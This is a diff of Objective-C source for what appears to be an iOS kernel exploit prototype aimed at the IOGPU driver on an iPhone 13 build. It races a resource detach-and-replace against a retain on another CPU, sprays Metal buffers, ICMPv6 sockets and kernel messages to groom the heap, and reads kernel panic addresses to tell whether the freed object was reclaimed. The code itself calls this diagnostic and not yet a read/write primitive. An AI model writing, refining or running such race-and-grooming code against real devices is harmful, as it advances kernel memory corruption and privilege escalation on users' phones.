-             p017_d_mode == 1 ? @"paced-reclaim-window" : @"interleaved");
-}
-
-static void *p017_thread_d(void *arg) {
-    (void)arg;
-    p017_set_thread_policy_tag(P017_AFFINITY_TAG_B);  /* CPU_B — shares the magazine */
-    p017_park_until_go();
-    if (p017_stop) return NULL;
-
-    long local_iter = 0;
-    int local_err = 0;
-
-    while (!p017_stop && p017_d_go) {
-        /* (FIX19) profile-driven grooming cycle */
-        id<MTLBuffer> burst[64] = {0};
-        int rounds = (p017_d_mode == 2) ? 2 : 1;
-        for (int r = 0; r < rounds; r++) {
-            int n = (p017_d_mode == 2) ? (p017_d_burst / 2) : p017_d_burst;
-            for (int i = 0; i < n; i++) {
-                uint32_t sid = 0;
-                burst[i] = p017_create_resource(&sid, 0);
-            }
-            for (int i = 0; i < n; i++) {
-                if (burst[i]) p017_drop_resource(&burst[i]);
-            }
-            if (p017_d_mode == 1 && p017_d_gap_us > 0) {
-                usleep((useconds_t)p017_d_gap_us);   /* reclaim window */
-            }
-            if (p017_d_kmsg_sz > 0) {
-                for (int k = 0; k < 8; k++)
-                    p017_kmsg_groom_cycle(p017_d_kmsg_sz);
-            }
-            int sfd[64];
-            int sfdn = 0;
-            int sn = (p017_d_mode == 2) ? (p017_d_burst / 2) : 32;
-            for (int i = 0; i < sn; i++) {
-                sfd[i] = socket(AF_INET6, SOCK_DGRAM, IPPROTO_ICMPV6);
-                if (sfd[i] >= 0) sfdn++;
-            }
-            for (int i = 0; i < sfdn; i++) close(sfd[i]);
-            if (sfdn == 0) local_err++;
-        }
-        local_iter++;
-
-        if ((local_iter & P017_ITER_FLUSH_MASK) == 0) {
-            p017_d_iters += local_iter;
-            p017_d_errs += local_err;
-            local_iter = 0;
-            local_err = 0;
-        }
-    }
-    p017_d_iters += local_iter;
-    p017_d_errs += local_err;
-    return NULL;
-}
-
-// ═══════════════════════════════════════════════════════════════
-// CALIBRATION
-// ═══════════════════════════════════════════════════════════════
 
 static int p017_calibrate(void) {
-    p017_log(@"=== p017 v2: fix16 stabilized magazine + slower A ===");
-    p017_log(@"[*] A on tag %d (CPU_A), B+C on tag %d (CPU_B)",
-             P017_AFFINITY_TAG_A, P017_AFFINITY_TAG_B);
-    p017_log(@"[*] A: continuous sel36 → fn4 → ldr P → taggedRetain(P)");
-    p017_log(@"[*] A: 750-cycle spin after each sel36 (widen fn4 window)");
-    p017_log(@"[*] B: 5 create+drop pre-position + detach+replace + 1-syscall reclaim");
-    p017_log(@"[*] C: %d threads of continuous create+drop (magazine cycling on CPU_B)",
-             P017_NUM_SPRAY_THREADS);
-    p017_log(@"[*] A↔B concurrent (different CPUs); B+C same magazine (same CPU)");
-    p017_log(@"[*] NOT KRW. Diagnostic only. Panic = race won (classify PC).");
-
-    if (p017_setup_metal() != 0) {
-        p017_log(@"[calib] Metal setup FAILED");
-        return -1;
-    }
+    p017_log(@"=== p017v2 fix21 calib (non-racing smoke) ===");
+    if (p017_setup_metal() != 0) { p017_log(@"[calib] Metal setup FAILED"); return -1; }
 
     p017_set_thread_policy_tag(P017_AFFINITY_TAG_A);
-
-    p017_persistent_buf = p017_create_resource(&p017_res_id, 1);
+    uint32_t rid = 0;
+    p017_persistent_buf = p017_create_from_page(p017_pool_pages[0], &rid, 1);
+    p017_res_id = rid;
     if (!p017_persistent_buf || p017_res_id == 0) {
         p017_log(@"[calib] Persistent resource create FAILED");
         return -1;
@@ -732,203 +420,156 @@ static int p017_calibrate(void) {
         p017_log(@"[calib] Persistent resourceRef FAILED");
         return -1;
     }
-    {
-        uint32_t dconn = (uint32_t)p017_device_conn;
-        uint32_t rconn = p017_res_conn_from(p017_persistent_ref);
-        uint32_t conn = dconn ? dconn : rconn;
-        p017_device_conn = conn;
-        p017_log(@"[calib] Persistent id=%u type=0x%x dconn=%u rconn=%u using=%u",
-                 p017_res_id, P017_RES_TYPE, dconn, rconn, conn);
-        if (!conn) {
-            p017_log(@"[calib] no IOGPU conn");
-            return -1;
-        }
-    }
+    uint32_t dconn = (uint32_t)p017_device_conn;
+    uint32_t rconn = p017_res_conn_from(p017_persistent_ref);
+    uint32_t conn = dconn ? dconn : rconn;
+    p017_device_conn = conn;
+    p017_log(@"[calib] Persistent id=%u type=0x%x conn=%u", p017_res_id, P017_RES_TYPE, conn);
+    if (!conn) return -1;
 
     kern_return_t kr = p017_sel36(p017_res_id);
-    if (kr != 0) {
-        p017_log(@"[calib] A sel36 FAILED kr=0x%x", kr);
-        return -1;
-    }
+    if (kr != 0) { p017_log(@"[calib] A sel36 FAILED kr=0x%x", (unsigned)kr); return -1; }
     p017_log(@"[calib] A sel36 SUCCESS");
 
-    if (p017_detach_replace(p017_persistent_buf) != 0) {
-        p017_log(@"[calib] B detach+replace FAILED");
+    if (p017_detach_replace() != 0) {
+        p017_log(@"[calib] B detach+replace FAILED kr2=0x%x", (unsigned)p017_last_krB);
         return -1;
     }
     p017_log(@"[calib] B detach+replace SUCCESS");
 
-    {
-        uint32_t sid = 0;
-        id<MTLBuffer> b = p017_create_resource(&sid, 0);
-        if (!b) {
-            p017_log(@"[calib] C spray smoke FAILED");
-            return -1;
-        }
-        p017_drop_resource(&b);
-        p017_log(@"[calib] C spray smoke ok");
-    }
+    id<MTLBuffer> smoke = p017_create_from_page(p017_pool_pages[1], NULL, 0);
+    if (!smoke) { p017_log(@"[calib] spray smoke FAILED"); return -1; }
+    smoke = nil;
+    p017_log(@"[calib] spray smoke ok");
 
     kr = p017_sel36(p017_res_id);
-    if (kr != 0) {
-        p017_log(@"[calib] A sel36-after-replace FAILED kr=0x%x", kr);
-        return -1;
-    }
-    p017_log(@"[calib] A sel36-after-replace SUCCESS — race armed");
+    if (kr != 0) { p017_log(@"[calib] A sel36-after-replace FAILED kr=0x%x", (unsigned)kr); return -1; }
+    p017_log(@"[calib] A sel36-after-replace SUCCESS — non-racing smoke passed");
     return 0;
 }
 
-// ═══════════════════════════════════════════════════════════════
-// RACE PHASE
-// ═══════════════════════════════════════════════════════════════
+static void p017_cleanup_all(void) {
+    p017_persistent_buf = nil;
+    p017_persistent_ref = NULL;
+    p017_mtl_device = nil;
+    for (int i = 0; i < p017_pool_n; i++) {
+        if (p017_pool_pages[i]) {
+            (void)vm_deallocate(mach_task_self(), (vm_address_t)p017_pool_pages[i], P017_RES_SIZE);
+            p017_pool_pages[i] = NULL;
+        }
+    }
+    p017_pool_n = 0;
+    if (p017_repl_page) {
+        (void)vm_deallocate(mach_task_self(), (vm_address_t)p017_repl_page, P017_RES_SIZE);
+        p017_repl_page = NULL;
+    }
+}
 
-static void p017_race(void) {
+static NSString *p017_race(void) {
     p017_stop = 0;
     p017_race_start = 0;
-    p017_thread_a_port = MACH_PORT_NULL;
-    p017_load_profile();             /* FIX19: burst/gap/mode from Documents */
-    p017_d_go = 1;                   /* FIX18: gc-pressure thread armed */
-    p017_a_iters = 0;
-    p017_b_iters = 0;
-    p017_c_iters = 0;
-    p017_d_iters = 0;
-    p017_d_errs = 0;
-    p017_a_errs = 0;
-    p017_b_errs = 0;
-    p017_c_errs = 0;
+    p017_a_iters = 0; p017_b_iters = 0; p017_a_errs = 0; p017_b_errs = 0;
+    p017_last_krA = 0; p017_last_krB = 0;
 
-    pthread_t td;
-    if (p017_spawn(&td, p017_thread_d, (void *)(uintptr_t)0) == 0) {
-        p017_log(@"[race] D gc-pressure thread started (magazine-overflow + inpcb claim)");
-    } else {
-        p017_log(@"[race] D spawn FAILED (continuing without GC pressure)");
-        p017_d_go = 0;
-    }
-
-    p017_log(@"[race] START %ds: A=tag%d B+C=tag%d (split CPU, %d C threads)",
-             P017_RACE_SEC, P017_AFFINITY_TAG_A, P017_AFFINITY_TAG_B, P017_NUM_SPRAY_THREADS);
-    p017_log(@"[race] build=%s  want cd8/d00 (live GMD) not cc8 (freed vt)", P017_BUILD);
-    p017_log(@"[race] A↔B concurrent; B+C same magazine; A spin=%d reclaim spin=%d",
-             P017_A_SPIN, P017_RECLAIM_SPIN);
-    p017_log(@"[race] panic PC class:");
-    p017_log(@"[race]   miss  0x%llx (+0xbda8 cc8)", (unsigned long long)A14_23F77_PANIC_CC8);
-    p017_log(@"[race]   want  0x%llx (+0xbdb8 retain) / 0x%llx (+0xbde0)",
+    pthread_t ta, tb;
+    int ea = p017_spawn(&ta, p017_thread_a, NULL);
+    int eb = p017_spawn(&tb, p017_thread_b, NULL);
+    p017_log(@"[race] START %ds build=%s A_spawn=%d(tag %d) B_spawn=%d(tag %d) C/D=NONE holdN=%d holdSpin=%d",
+             P017_RACE_SEC, P017_BUILD, ea, P017_AFFINITY_TAG_A, eb, P017_AFFINITY_TAG_B,
+             P017_HOLD_N, P017_HOLD_SPIN);
+    p017_log(@"[race] HONEST BAR: cd8 (0x%llx) / d00 (0x%llx) = live-GMD retain/swap on user IOMD (NOT KRW). "
+             "cc8 (0x%llx) / fn4+0xb8 = autda reject (wrong occupant or freed vt).",
              (unsigned long long)A14_23F77_PANIC_RETAIN_BLRAA,
-             (unsigned long long)A14_23F77_PANIC_RELEASE_BLRAA);
-
-    pthread_t ta, tb, tc[P017_NUM_SPRAY_THREADS];
-    p017_spawn(&ta, p017_thread_a, NULL);
-    p017_spawn(&tb, p017_thread_b, NULL);
-    for (int i = 0; i < P017_NUM_SPRAY_THREADS; i++)
-        p017_spawn(&tc[i], p017_thread_c, (void *)(uintptr_t)i);
+             (unsigned long long)A14_23F77_PANIC_RELEASE_BLRAA,
+             (unsigned long long)A14_23F77_PANIC_CC8);
     p017_race_start = 1;
 
-    const int race_ms = P017_RACE_SEC * 1000;
-    for (int t_ms = P017_REPORT_MS; t_ms <= race_ms; t_ms += P017_REPORT_MS) {
+    BOOL killed = NO;
+    NSString *docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
+    NSString *killP = [docs stringByAppendingPathComponent:@"p017_noarm.txt"];
+    int ticks = (P017_RACE_SEC * 1000) / P017_REPORT_MS;
+    int secCounter = 0;
+    for (int i = 0; i < ticks; i++) {
         usleep(P017_REPORT_MS * 1000);
-        if (p017_stop) break;
-        p017_log_rate(@"[race] t=%dms A=%ld B=%ld C=%ld errA=%d errB=%d errC=%d",
-                      t_ms, p017_a_iters, p017_b_iters, p017_c_iters,
-                      p017_a_errs, p017_b_errs, p017_c_errs);
+        if ([NSFileManager.defaultManager fileExistsAtPath:killP]) {
+            killed = YES;
+            p017_log_raw("p017_noarm.txt seen mid-race — stopping race threads cleanly\n", YES);
+            break;
+        }
+        secCounter++;
+        BOOL doSync = (secCounter % 5 == 0);   /* F_FULLFSYNC at most once/sec, monitor thread only */
+        char line[256];
+        int n = snprintf(line, sizeof(line),
+                         "[race] t=%dms A_ok=%ld A_err=%d B_cycles=%ld B_err=%d lastKrA=0x%x lastKrB=0x%x%s\n",
+                         (i + 1) * P017_REPORT_MS, p017_a_iters, p017_a_errs, p017_b_iters, p017_b_errs,
+                         (unsigned)p017_last_krA, (unsigned)p017_last_krB, killed ? " [KILLED]" : "");
+        pthread_mutex_lock(&p017_log_mu);
+        if (p017_fd >= 0 && n > 0) {
+            (void)write(p017_fd, line, (size_t)n);
+            if (doSync) (void)fcntl(p017_fd, F_FULLFSYNC);
+        }
+        pthread_mutex_unlock(&p017_log_mu);
     }
 
     p017_stop = 1;
-    p017_d_go = 0;                   /* FIX18: stop the gc-pressure thread */
-    pthread_join(ta, NULL);
-    pthread_join(tb, NULL);
-    for (int i = 0; i < P017_NUM_SPRAY_THREADS; i++)
-        pthread_join(tc[i], NULL);
-    pthread_join(td, NULL);
+    if (ea == 0) pthread_join(ta, NULL);
+    if (eb == 0) pthread_join(tb, NULL);
 
-    p017_log(@"[race] FINAL A=%ld B=%ld C=%ld D=%ld errA=%d errB=%d errC=%d errD=%d",
-             p017_a_iters, p017_b_iters, p017_c_iters, p017_d_iters,
-             p017_a_errs, p017_b_errs, p017_c_errs, p017_d_errs);
-    p017_log(@"[race] SURVIVED — check ips if panicked; else race missed");
-}
-
-// ═══════════════════════════════════════════════════════════════
-// MAIN ENTRY
-// ═══════════════════════════════════════════════════════════════
-
-static NSString *p017_return_log(NSString *tag) {
-    if (p017_fp) { fflush(p017_fp); fclose(p017_fp); p017_fp = NULL; }
-    NSString *docs = [NSSearchPathForDirectoriesInDomains(
-        NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
-    NSString *path = [docs stringByAppendingPathComponent:
-        @"p017_confused_deputy_log.txt"];
-    NSString *body = [NSString stringWithContentsOfFile:path
-                                               encoding:NSUTF8StringEncoding
-                                                  error:nil] ?: @"(no log file)";
-    return [NSString stringWithFormat:
-            @"=== LIVE TAP %s (%@) ===\n%@\n",
-            P017_BUILD, tag, body];
+    NSString *verdict = [NSString stringWithFormat:
+        @"[race] %@ A_ok=%ld A_err=%d B_cycles=%ld B_err=%d. SURVIVED window (if panicked, unslid = PC - KernelCache_slide only; classify cc8/fn4 vs cd8/d00). NOT KRW. hasKread=NO",
+        killed ? @"STOPPED by p017_noarm.txt:" : @"FINAL", p017_a_iters, p017_a_errs, p017_b_iters, p017_b_errs];
+    p017_log(@"%@", verdict);
+    return verdict;
 }
 
 @implementation P017ConfusedDeputy
 
 + (NSString *)tap {
-    p017_stop = 1;
-    p017_race_start = 0;
-    if (p017_fp) { fclose(p017_fp); p017_fp = NULL; }
-    p017_drop_resource(&p017_persistent_buf);
-    p017_persistent_ref = NULL;
-    p017_res_id = 0;
-    p017_device_conn = 0;
-    p017_mtl_device = nil;
-    p017_thread_a_port = MACH_PORT_NULL;
-    p017_stop = 0;
+    NSString *docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
+    NSFileManager *fm = NSFileManager.defaultManager;
+
+    if ([fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p017_noarm.txt"]]) {
+        return @"p017 KILLED by Documents/p017_noarm.txt (before log open). hasKread=NO";
+    }
+    static int s_p017_once = 0;
+    if (s_p017_once) {
+        return @"p017 already ran in this process — force-quit app before re-running (log NOT wiped). hasKread=NO";
+    }
+    s_p017_once = 1;
 
     NSString *gate = [LabDeviceProfile stopUnlessA14_23F77:@"p017v2"];
     if (gate) return gate;
 
-    p017_log(@"========================================");
-    p017_log(@"BUILD %s (compiled %s %s)", P017_BUILD, __DATE__, __TIME__);
-    p017_log(@"fix16: A on tag %d (CPU_A), B+C on tag %d (CPU_B) — split CPU + stabilized magazine",
-             P017_AFFINITY_TAG_A, P017_AFFINITY_TAG_B);
-    p017_log(@"target: iPhone13,2 A14 26.5/23F77");
-    p017_log(@"ABI pins: sel=%u scIn=%u scOut=%u len=0x%x type=0x%x size=0x%x",
-             P017_SEL36, P017_SEL36_SCIN, P017_SEL36_SCOUT,
-             (unsigned)P017_SEL36_LEN, (unsigned)P017_RES_TYPE, (unsigned)P017_RES_SIZE);
-    p017_log(@"");
-    p017_log(@"Race shape (fix16 stabilized magazine + slower A):");
-    p017_log(@"  CPU_A (tag %d): A = continuous sel36 + 750-cycle spin", P017_AFFINITY_TAG_A);
-    p017_log(@"    sel36 → fn4 → ldr [SysMemory+0x90] → taggedRetain(P)");
-    p017_log(@"    750-cycle spin widens fn4 window for B's reclaim");
-    p017_log(@"  CPU_B (tag %d): B = 5 create+drop + detach+replace + 1-syscall reclaim", P017_AFFINITY_TAG_B);
-    p017_log(@"    5 create+drop pre-positions magazine");
-    p017_log(@"    zfree(P) → hold (pop P) → spin");
-    p017_log(@"  CPU_B (tag %d): C = %d threads of continuous create+drop", P017_AFFINITY_TAG_B, P017_NUM_SPRAY_THREADS);
-    p017_log(@"    magazine cycling — helps reclaim timing");
-    p017_log(@"");
-    p017_log(@"A↔B concurrent (different CPUs). B+C same magazine (same CPU).");
-    p017_log(@"For cd8: B zfree(P) + reclaim must beat A's taggedRetain(P).");
-    p017_log(@"A's 750-cycle spin widens fn4 window (~3µs extra).");
-    p017_log(@"");
-    p017_log(@"ips classify (unslid = live - KernelCache_slide):");
-    p017_log(@"  miss  PC 0x%llx  (+0xbda8 cc8) — P freed, autda zeroed vt",
-             (unsigned long long)A14_23F77_PANIC_CC8);
-    p017_log(@"  want  PC 0x%llx  (+0xbdb8 retain) — P reclaimed, live GMD",
-             (unsigned long long)A14_23F77_PANIC_RETAIN_BLRAA);
-    p017_log(@"  want  PC 0x%llx  (+0xbde0 release) — P reclaimed, live GMD",
-             (unsigned long long)A14_23F77_PANIC_RELEASE_BLRAA);
-    p017_log(@"========================================");
+    BOOL armRace = [fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p017_arm.txt"]];
 
-    if (p017_calibrate() != 0) {
-        p017_log(@"=== verdict: CALIB FAILED ===");
-        p017_log(@"NOT KRW. Diagnostic only.");
-        return p017_return_log(@"calib failed");
+    NSString *path = [docs stringByAppendingPathComponent:@"p017_confused_deputy_log.txt"];
+    p017_fd = open([path UTF8String], O_CREAT | O_APPEND | O_WRONLY, 0644);
+    if (p017_fd < 0) return @"p017 log open failed. hasKread=NO";
+
+    p017_log(@"=== p017v2 session %@ build=%s armRace=%d ===",
+             LabLocalMilitaryNow(), P017_BUILD, (int)armRace);
+    p017_log(@"IDENT iPhone13,2/23F77 gate passed. fix21: A tag%d tight sel36, B alone tag%d 8-GMD live-hold burst on preallocated pages; C/D cross-zone churn REMOVED.", P017_AFFINITY_TAG_A, P017_AFFINITY_TAG_B);
+    p017_log(@"static note: vptr autda salt = P | 0xcda1<<48 (address-bound; kslide cannot forge); only real GMD constructed at P authenticates.");
+
+    p017_stop = 0; p017_race_start = 0;
+    if (p017_setup_pool() != 0 || p017_calibrate() != 0) {
+        p017_log(@"=== verdict: CALIB/POOL FAILED — race not run. NOT KRW. hasKread=NO ===");
+        p017_cleanup_all();
+        close(p017_fd); p017_fd = -1;
+        return [NSString stringWithFormat:@"p017v2 %s calib/pool failed. hasKread=NO", P017_BUILD];
     }
 
-    p017_race();
-
-    p017_log(@"=== verdict: SURVIVED race window (or check ips if panicked) ===");
-    p017_log(@"note: cc8 = reclaim miss; cd8/d00 = live GMD (race won)");
-    p017_log(@"NOT KRW. Diagnostic only.");
-
-    if (p017_persistent_buf) {
-        p017_drop_resource(&p017_persistent_buf);
+    NSString *ret = nil;
+    if (!armRace) {
+        ret = [NSString stringWithFormat:@"p017v2 %s UNARMED calib smoke PASSED (no race threads run; ARMORY p017_arm.txt enables race). hasKread=NO", P017_BUILD];
+        p017_log(@"%@", ret);
+    } else {
+        ret = p017_race();
     }
-    return p017_return_log(@"finished");
+
+    p017_cleanup_all();
+    close(p017_fd); p017_fd = -1;
+    return ret ?: @"p017 done. hasKread=NO";
 }
 
 @end
